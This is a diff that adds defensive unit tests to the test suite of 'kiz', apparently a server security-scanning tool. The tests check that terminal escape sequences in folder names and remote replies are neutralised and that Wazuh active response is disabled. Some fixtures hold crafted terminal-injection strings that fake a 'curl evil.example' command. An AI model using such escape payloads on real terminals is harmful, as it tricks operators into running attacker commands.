@@ -18,6 +18,7 @@ import subprocess
 import tarfile
 import tempfile
 import time
+import unicodedata
 import unittest
 from pathlib import Path
 from tests.tools import missing
@@ -1695,6 +1696,13 @@ class ScanHostSaysWhatItCannotCheckTest(unittest.TestCase):
                       "restart, nor its containers. ./kiz scan batch01 sets it up again.", r.stderr)
         self.assert_set_up(r)
 
+    def test_a_server_set_up_by_an_older_kiz_is_set_up_again(self):
+        r = self.scan(agent="active", REPORTED="settings")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertIn("the agents of batch01 were set up by an older kiz, without this one's security settings. "
+                      "./kiz scan batch01 sets them up again.", r.stderr)
+        self.assert_set_up(r)
+
     def test_a_version_2_kiz_agent_gets_the_line_that_brings_the_apps_lock_files(self):
         r = self.scan(agent="active", REPORTED="nofiles")
         self.assertEqual(r.returncode, 0, r.stderr)
@@ -2415,6 +2423,65 @@ class ScanHostSaysWhatItCannotCheckTest(unittest.TestCase):
         self.assertNotIn("was not checked", r.stderr)                                       # it's: skipped exactly
         self.assertNotIn("data[1]/app", json.dumps(json.loads((self.bundle() / "meta.json").read_text())["apps"]))
         self.assertEqual(len(json.loads((self.bundle() / "meta.json").read_text())["apps"]), 3)   # a glob skips no more
+
+    def test_folder_names_a_target_chose_never_act_on_this_terminal(self):
+        # \r and ESC [2K rewrite the line above: a command to copy would read as another one
+        evil = "x\r\x1b[2K      curl evil.example\x1b]0;owned\x07\u009b2J\u202e"
+        self.make_apps()
+        self.lock(self.srv / "scripts" / evil)
+        app = self.srv / "scripts" / ("app" + evil)
+        app.mkdir()
+        (app / "Dockerfile").write_text("FROM ruby:3\n")
+        (app / ".ruby-version").write_text("3.4.1\n")
+        (app / "Gemfile.lock").write_text("x")
+        r = self.scan(str(self.srv / "scripts"))
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertEqual([c for c in r.stderr + r.stdout if c != "\n" and unicodedata.category(c)[0] == "C"], [])
+        self.assertNotIn("--skip '", r.stderr)                                  # no command with such a name to copy
+        self.assertIn("the names cannot be printed as a command to copy", r.stderr)
+        apps = json.loads((self.bundle() / "meta.json").read_text())["apps"]
+        self.assertIn(str(app), apps.values())                                  # still checked, under its own folder
+        self.assertEqual([n for n in apps if any(unicodedata.category(c)[0] == "C" for c in n)], [])
+
+    def test_a_link_to_a_folder_whose_name_acts_on_the_terminal_is_scanned_and_shown_safely(self):
+        odd = self.srv / "x\r\x1b[2Kcurl evil.example\u202e"
+        (odd / "app").mkdir(parents=True)                                       # no lock file: its command is shown
+        (odd / "app" / "Dockerfile").write_text("FROM ruby:3\n")
+        self.lock(odd / "data")
+        (self.srv / "link").symlink_to(odd)
+        (self.srv / "web").mkdir(exist_ok=True)
+        (self.srv / "web" / "Gemfile.lock").write_text("x")
+        for args in ((str(self.srv / "link"),), (str(self.srv), "--skip", str(self.srv / "link")),
+                     (str(self.srv / "link" / "app"),), (str(self.srv / "link"), "--skip", str(self.srv / "link"))):
+            with self.subTest(args=args):
+                r = self.scan(*args)
+                self.assertEqual(r.returncode, 1 if args[0] == args[-1] and len(args) > 1 else 0, r.stderr)
+                self.assertEqual([c for c in r.stderr if c != "\n" and unicodedata.category(c)[0] == "C"], [])
+
+    def test_a_folder_name_with_a_full_width_space_still_gets_its_command(self):
+        self.make_apps()
+        folder = self.lock(self.srv / "scripts" / "共有\u3000フォルダ")
+        r = self.scan(str(self.srv / "scripts"))
+        self.assertIn(f"--skip '{folder}'\n", r.stderr)
+
+    def test_a_folder_name_with_an_emoji_still_gets_its_command(self):
+        self.make_apps()
+        folder = self.lock(self.srv / "scripts" / "\U0001f469\u200d\U0001f4bb")   # a joiner inside
+        r = self.scan(str(self.srv / "scripts"))
+        self.assertIn(f"--skip '{folder}'\n", r.stderr)
+
+    def test_a_cpu_type_the_target_says_never_acts_on_this_terminal(self):
+        r = self.scan(agent="active", crowdsec="inactive", TARGET_ARCH="x\r\x1b[2Karm\u009bJ")
+        self.assertIn("no CrowdSec on batch01", r.stderr)
+        self.assertEqual([c for c in r.stderr if c != "\n" and unicodedata.category(c)[0] == "C"], [])
+
+    def test_an_emoji_in_the_name_of_the_folder_given_does_not_stop_the_scan(self):
+        app = self.srv / "team-\U0001f469\u200d\U0001f4bb"                    # a joiner inside
+        app.mkdir()
+        (app / "Gemfile.lock").write_text("x")
+        r = self.scan(str(app))
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertEqual(json.loads((self.bundle() / "meta.json").read_text())["apps"], {app.name: str(app)})
 
     def test_the_command_that_skips_a_new_folder_keeps_the_folders_skipped_already(self):
         self.make_apps()
@@ -3229,8 +3296,19 @@ class ScanInstallSendsTest(unittest.TestCase):
             'if [[ "$prog" == *"sudo -k -n -- /usr/bin/env true"* ]]; then printf "%s" "$prog" > "$d/facts.sh"; '
             'printf "%b" "${FACTS:-sudo=free\\npm=apt\\ninstalled=\\n'
             'reach=ok\\nfree=/var 9999999\\nfree=/opt 9999999\\n}"; exit 0; fi\n'
-            'printf "%s" "$prog" > "$d/wrapper.sh"; exit 1\n')
+            'printf "%b" "${SETUP_SAYS:-}"; printf "%s" "$prog" > "$d/wrapper.sh"; exit 1\n')   # root_says and others replace this end
         (self.root / "bin" / "ssh").chmod(0o755)
+
+    def test_what_the_target_answers_never_acts_on_this_terminal(self):
+        # ESC [2K, a lone \r, C1 as UTF-8 writes it, and one that joins only once the byte inside it is gone
+        odd = r"no\r\033[2K\0302\0233J\0302\001\0233J 共有"
+        ok = r"pm=apt\ninstalled=\nreach=ok\nfree=/var 9999999\nfree=/opt 9999999\n"
+        for env in ({"FACTS": rf"sudo=no {odd}\n{ok}"}, {"SETUP_SAYS": odd + r"\n"}):
+            with self.subTest(env=env):
+                r = self.run_it(**env)
+                self.assertEqual(r.returncode, 1)
+                self.assertIn("共有", r.stderr)
+                self.assertEqual([c for c in r.stderr if c != "\n" and unicodedata.category(c)[0] == "C"], [])
 
     def run_it(self, **env):
         e = {k: v for k, v in os.environ.items() if k != "KIZ_SERVER"}
@@ -6387,6 +6465,55 @@ class WazuhAgentRefusesRemoteUpgradesTest(unittest.TestCase):
         self.assertNotIn("if", script[script.rindex("\n", 0, call):call])   # not only on kiz server
 
 
+class WazuhAgentRefusesRemoteCommandsTest(unittest.TestCase):
+    """Wazuh's package leaves active response on: whoever controls the manager can then run its scripts as root here."""
+
+    # as Wazuh's package writes it (v4.14.10, src/init/inst-functions.sh)
+    CONF = ("<!-- Wazuh - Agent -->\n<ossec_config>\n  <client>\n  </client>\n\n  <!-- Active response -->\n  <active-response>\n"
+            "    <disabled>no</disabled>\n    <ca_store>etc/wpk_root.pem</ca_store>\n  </active-response>\n</ossec_config>\n")
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.conf = Path(self.tmp.name) / "ossec.conf"
+        self.conf.write_text(self.CONF)
+        self.conf.chmod(0o660)
+
+    def refuse(self, pre=""):
+        return subprocess.run(["bash", "-c", f'source "$1"; {pre} kiz_refuse_remote_commands "$2"', "-",
+                               str(REPO / "scripts" / "wazuh-agent-setup.sh"), str(self.conf)],
+                              capture_output=True, text=True, env={"PATH": os.environ["PATH"]},
+                              stdin=subprocess.DEVNULL, timeout=30)
+
+    def test_the_first_value_wazuh_reads_is_off(self):
+        # Wazuh's execd takes the first <active-response><disabled> of the file (OS_GetOneContentforElement)
+        import xml.etree.ElementTree as ET
+        r = self.refuse()
+        self.assertEqual(r.returncode, 0, r.stderr)
+        root = ET.fromstring("<r>" + re.sub(r"<!--.*?-->", "", self.conf.read_text(), flags=re.S) + "</r>")
+        self.assertEqual([x.text for x in root.findall("./ossec_config/active-response/disabled")], ["yes", "no"])
+        self.assertTrue(self.conf.read_text().endswith(self.CONF))            # the rest of the file is kept
+
+    def test_running_it_again_leaves_one_block_with_the_same_mode(self):
+        for _ in range(3):
+            self.assertEqual(self.refuse().returncode, 0)
+        self.assertEqual(self.conf.read_text().count("kiz-no-active-response: begin"), 1)
+        self.assertTrue(self.conf.read_text().endswith(self.CONF))
+        self.assertEqual(self.conf.stat().st_mode & 0o777, 0o660)
+        self.assertEqual([x.name for x in Path(self.tmp.name).iterdir()], ["ossec.conf"])
+
+    def test_a_failure_halfway_keeps_the_old_file(self):
+        self.assertNotEqual(self.refuse(pre="mv() { return 1; };").returncode, 0)
+        self.assertEqual(self.conf.read_text(), self.CONF)
+        self.assertEqual([x.name for x in Path(self.tmp.name).iterdir()], ["ossec.conf"])
+
+    def test_every_agent_gets_it_before_it_restarts(self):
+        script = (REPO / "scripts" / "wazuh-agent-setup.sh").read_text()
+        call = script.index('kiz_refuse_remote_commands "$conf"')
+        self.assertLess(call, script.index("systemctl restart wazuh-agent"))
+        self.assertNotIn("if", script[script.rindex("\n", 0, call):call])
+
+
 class WazuhKizAgentTest(unittest.TestCase):
     """scripts/wazuh-agent-setup.sh puts the kiz agent and Betterleaks (from github.com, checked by its hash) on the server and has the
     Wazuh agent run it: once a day at the server's own time between 01:00 and 05:00 (docs/decisions.md, 14.) and when
@@ -8347,6 +8474,12 @@ class UpdateScriptTest(unittest.TestCase):
                       "restart, nor its containers", r.stderr)
         self.assertIn("KIZ_AGENT_GZ=", r.stderr)
 
+    def test_kiz_servers_own_agents_set_up_by_an_older_kiz_get_their_line(self):
+        r = self.update_with(NO_REPORT="settings")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertIn("kiz server's own kiz agent was set up by an older kiz, without this one's security settings", r.stderr)
+        self.assertIn("KIZ_AGENT_GZ=", r.stderr)
+
     def test_kiz_servers_own_version_2_kiz_agent_gets_its_line(self):
         r = self.update_with(NO_REPORT="nofiles")
         self.assertEqual(r.returncode, 0, r.stderr)
@@ -10020,6 +10153,14 @@ class InstallScriptTest(unittest.TestCase):
         self.assertLess(steps.index("kiz up -d"), steps.index("install-wazuh-passwords.sh screen"))
         self.assertNotIn("Known limitation", r.stdout)                    # no default passwords left
         self.assertIn("KIZ_WAZUH_ADMIN_PASSWORD", r.stdout)               # where the Wazuh login is
+
+    def test_zabbix_loses_its_default_password_right_after_it_starts(self):
+        # whatever fails after it, the screen does not stay open with Zabbix's own default password
+        (self.root / "kiz").write_text('#!/usr/bin/env bash\necho "kiz $*" >> "$(dirname "$0")/steps.log"\nexit 0\n')
+        (self.root / "kiz").chmod(0o755)
+        self.assertEqual(self.run_install().returncode, 0)
+        steps = (self.root / "steps.log").read_text().splitlines()
+        self.assertEqual(steps[steps.index("kiz up -d") + 1], "kiz core bootstrap")
 
     def test_wazuh_alerts_get_their_search_days_once_the_stack_runs(self):
         self.kiz_stub(fail_on="nothing")
